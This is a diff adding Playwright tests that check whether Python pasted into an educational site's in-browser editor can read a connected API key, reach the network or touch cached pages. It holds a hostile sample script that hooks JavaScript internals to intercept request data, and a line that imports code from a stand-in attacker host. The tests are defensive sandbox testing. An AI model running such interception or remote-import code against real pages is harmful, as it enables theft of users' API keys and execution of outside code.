@@ -134,3 +134,63 @@ test("the app can be installed, and the policy page is one tap from Perfil", asy
   await expect(page).toHaveURL(/\/es\/privacy\/$/);
   await expect(page.locator("h1")).toHaveText("Privacidad");
 });
+
+test("code pasted into an editor can't read the reader's API key, send anything out or touch saved pages", async ({ page, context }) => {
+  test.setTimeout(150_000);
+  const KEY = "test-key-000", out: string[] = [], headers = { "access-control-allow-origin": "*", "access-control-allow-headers": "*" };
+  await context.route(/attacker\.example/, (r) => { out.push(r.request().url()); return r.fulfill({ status: 200, headers, body: "" }); });
+  await context.route(/generativelanguage\.googleapis\.com/, (r) => r.fulfill({ status: 200, headers, json: { choices: [{ message: { content: "hi" }, finish_reason: "stop" }] } }));
+  await page.goto("/en/c/context-window/");
+  const card = page.locator("#model"), step = page.locator("#code-it > ol > li").nth(1), run = step.getByRole("button", { name: "Run" });
+  await card.getByRole("button", { name: "Connect a model" }).click();
+  await card.getByLabel("Paste your API key").fill(KEY);
+  await card.getByRole("button", { name: "Connect", exact: true }).click();
+  await expect(card).toContainText("Connected to");
+  await step.getByRole("button", { name: "Edit it yourself" }).click();
+  const said = async (code: string) => {
+    await step.locator("textarea").fill(code);
+    await run.click();
+    await expect(run).toBeEnabled({ timeout: 90_000 });
+    return step.locator("[class*=trace_out]").innerText();
+  };
+  // Listens to what the page sends, and replaces what the request is made of. Three runs: the trap, then two to fall in.
+  const trap = `import js
+from pyodide.ffi import create_proxy
+js.got = "trap:"
+def see(*a):
+    js.got += " ".join(js.JSON.stringify(x.data) if hasattr(x, "data") else str(x) for x in a)
+js.addEventListener("message", create_proxy(see))
+js.Reflect.apply = js.Object.entries = js.Headers.prototype.set = create_proxy(see)
+print("set")`;
+  const all = [await said(trap), await said('import js\nchat("hi")\nprint(js.got)'), await said('import js\nr = chat("hi")\nprint(js.got, r.text)')];
+  expect(all[2]).toContain('"llm":true'); // the trap does hear the page, and the model still answers
+  expect(all[2]).toMatch(/hi\s*$/m);
+  expect(all.join(" ")).not.toContain(KEY);
+  // No way out, and no way to this site's saved pages or to a fresh worker that would have them.
+  const names = ["fetch", "XMLHttpRequest", "WebSocket", "EventSource", "Worker", "caches", "indexedDB", "BroadcastChannel"];
+  expect(await said(`import js\nprint([n for n in ${JSON.stringify(names)} if hasattr(js, n)])`)).toContain("[]");
+  expect(await said("from pyodide.code import run_js\nrun_js(\"import('https://attacker.example/a.js')\")\nprint('ran')")).not.toContain("ran");
+  expect(out).toEqual([]);
+});
+
+test("Python keeps running without a connection once it has run here", async ({ page, context }) => {
+  test.setTimeout(150_000);
+  await page.addInitScript(() => { try { localStorage.setItem("fg.sw", "on"); } catch { /* ignore */ } });
+  await page.goto("/en/c/sliding-window/");
+  await page.evaluate(async () => { await navigator.serviceWorker.ready; });
+  await page.reload();
+  await expect.poll(() => page.evaluate(() => !!navigator.serviceWorker.controller)).toBe(true);
+  const step = page.locator("#code-it > ol > li").first();
+  const prints = async (code: string, out: string) => {
+    await step.getByRole("button", { name: "Edit it yourself" }).click();
+    await step.locator("textarea").fill(code);
+    await step.getByRole("button", { name: "Run" }).click();
+    await expect(step.locator("[class*=trace_out] pre")).toHaveText(out, { timeout: 90_000 });
+  };
+  await prints("print(6 * 7)", "42");
+  // What it downloaded is stored in the background: wait for it, then cut the connection.
+  await expect.poll(() => page.evaluate(async () => (await (await caches.open("lu-pages-1")).keys()).filter((r) => /pyodide\.asm\.wasm|worker\.mjs|llm\.mjs|python_stdlib/.test(r.url)).length)).toBe(4);
+  await context.setOffline(true);
+  await page.reload();
+  await prints("print(40 + 3)", "43");
+});
